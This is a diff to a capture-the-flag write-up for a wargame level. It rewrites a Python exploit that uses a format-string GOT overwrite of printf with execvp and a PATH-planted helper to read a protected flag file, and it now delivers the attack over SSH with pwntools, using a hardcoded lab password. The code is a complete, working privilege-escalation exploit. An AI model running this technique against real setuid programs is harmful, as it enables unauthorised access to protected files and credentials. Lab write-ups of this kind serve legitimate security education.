@@ -65,39 +65,41 @@ Split into byte0 (`%hhn`) + bytes1:2 (`%hn`). Use **positional widths (`%1$Nc`)*
 
 ## 5. Exploit (self-contained)
 
+Delivery is **pwntools + SSH**. pwntools resolves `execvp` from the VM's libc (`nm -D`),
+uploads + compiles the helper on the VM, then runs `riviera` with `HOME` on `PATH`.
+
 ```python
-#!/usr/bin/env python3
-# riviera: printf(tag) is called twice. 1st overwrites printf@GOT with execvp via
-# format string; 2nd becomes execvp(tag) -> runs PATH-planted helper (named == tag)
-# as flag04 (execvp preserves euid). Helper reads the flag via syscalls.
-import os, re, struct, subprocess, sys
+from pwn import *
+context.clear(arch='amd64', os='linux')
 
-HOME, RIVIERA = "/home/level04", "/home/level04/riviera"
-FLAG = "/home/flag04/.pass"
-GOT  = 0x404010                                         # printf@GOT (objdump -R)
-base = int(subprocess.check_output(
-    ["grep","-m1","libc.so.6","/proc/self/maps"]).split(b"-")[0], 16)   # ASLR off
-EXECVP = base + 0xef060
+HOME, GOT, BASE = '/home/level04', 0x404010, 0x7ffff7c00000   # printf@GOT, libc base (ASLR off)
+shell = ssh(host='localhost', user='level04', port=4242,
+            password='8c33zqo7hytqnsx9h3nb4juf3rdjbd80')
 
+# 1) resolve execvp from the VM's libc (note: strip the @@GLIBC suffix in nm output)
+EXECVP = None
+for line in shell.process(['nm','-D','/lib/x86_64-linux-gnu/libc.so.6']).recvall().split(b'\n'):
+    f = line.split()
+    if len(f) >= 3 and f[-1].split(b'@')[0] == b'execvp':
+        EXECVP = BASE + int(f[0], 16); break
 b0, w = EXECVP & 0xff, (EXECVP >> 8) & 0xffff
-TAG = ("%%1$%dc%%10$hhn%%1$%dc%%11$hn" % (b0, w-b0)).encode()   # positional widths
-assert len(TAG) <= 31 and b"/" not in TAG
-helper = os.path.join(HOME, TAG.decode("latin-1"))
 
-open("/tmp/h.c","w").write(
-    '#include <fcntl.h>\n#include <unistd.h>\n'
-    'int main(void){char b[256];int f=open("%s",O_RDONLY);if(f<0)return 1;ssize_t n;'
-    'while((n=read(f,b,sizeof b))>0){if(write(1,b,n)<0)return 1;}return 0;}\n' % FLAG)
-subprocess.run(["gcc","-O2","-o",helper,"/tmp/h.c"], stderr=subprocess.DEVNULL, check=True)
+# 2) format string that overwrites the low 3 bytes of printf@GOT with execvp
+TAG = ('%%1$%dc%%10$hhn%%1$%dc%%11$hn' % (b0, w - b0)).encode()
 
-msg = struct.pack("<Q", GOT) + struct.pack("<Q", GOT+1)
-env = {**os.environ, "PATH": HOME + ":" + os.environ.get("PATH","")}
-out = subprocess.run([RIVIERA], input=TAG+b"\n"+msg+b"\n", env=env,
-                     stdout=subprocess.PIPE, stderr=subprocess.STDOUT, timeout=8).stdout
-try: os.remove(helper)
-except OSError: pass
-m = re.search(rb"[a-z0-9]{32}", out)
-print("\n[+] flag04 = %s" % (m.group(0).decode() if m else "FAIL"))
+# 3) plant a helper named exactly `tag` on PATH (it cats the flag via raw syscalls)
+helper_c = ('#include <fcntl.h>\n#include <unistd.h>\n'
+            'int main(void){char b[256];int f=open("/home/flag04/.pass",O_RDONLY);'
+            'if(f<0)return 1;ssize_t n;while((n=read(f,b,sizeof b))>0)'
+            '{if(write(1,b,n)<0)return 1;}return 0;}\n')
+shell.upload_data(helper_c.encode(), '/tmp/h.c')
+shell.process(['gcc','-O2','-o', HOME+'/'+TAG.decode(), '/tmp/h.c']).recvall()
+
+# 4) run riviera; msg holds the two GOT target addresses (positional args 10/11)
+io = shell.process(['/home/level04/riviera'], env={'PATH': HOME + ':/usr/bin:/bin'})
+io.sendline(TAG)                      # tag  (format string)
+io.sendline(p64(GOT) + p64(GOT + 1))  # message (positional %n targets)
+print(io.recvall(timeout=5).decode(errors='replace'))
 ```
 
 **The helper ELF must never use `system`/`sh`** — it reads via raw open+read syscalls (embedded above).
